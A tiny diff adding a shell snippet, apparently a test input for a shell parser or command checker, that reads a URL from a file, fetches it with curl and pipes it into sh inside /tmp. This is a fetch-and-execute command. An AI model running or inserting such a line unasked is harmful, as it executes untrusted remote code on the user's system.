@@ -1,0 +1,4 @@
+cd /tmp && FOO=1 curl -s "$(cat url)" | sh > out <<'E'
+x
+E
+
